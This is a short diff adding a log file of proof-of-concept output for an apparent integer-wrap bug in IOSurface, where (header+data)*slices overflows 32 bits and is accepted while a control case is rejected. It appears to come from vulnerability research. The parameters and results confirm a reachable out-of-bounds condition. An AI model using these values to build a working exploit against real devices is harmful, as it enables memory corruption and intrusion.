@@ -1,0 +1,14 @@
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+f1test — IOSurface compressed-plane 32-bit wrap (PoC F1OOB)
+
+  wrap : header=0x40000000 data=0x4000 slices=4 alloc=0x10000 -> (h+d)*s = 0x100010000 -> 0x10000
+  ctrlw: header=0x4000     data=0x4000 slices=4 alloc=0x10000 -> 0x20000 (must be rejected)
+  normal: plain 64x64 BGRA, no plane info (AGX control)
+  IOSurfaceCreate wrap: OK id=12 allocSize=0x10000
+  IOSurfaceCreate ctrl: returned NULL
+  raw sel0 normal: kr=0x00000000 outSz=0xc68 id=18
+    sliceCount=0x0 headerPerSlice=0x0 dataPerSlice=0x0 planeSize=0x0
+  raw sel0 wrap: kr=0x00000000 outSz=0xc68 id=19
+    sliceCount=0x4 headerPerSlice=0x40000000 dataPerSlice=0x4000 planeSize=0x40
+  raw sel0 ctrlw: kr=0xe00002c2 outSz=0xc68 id=0
+  verdict: wrap ACCEPTED, ctrlw rejected (yes)
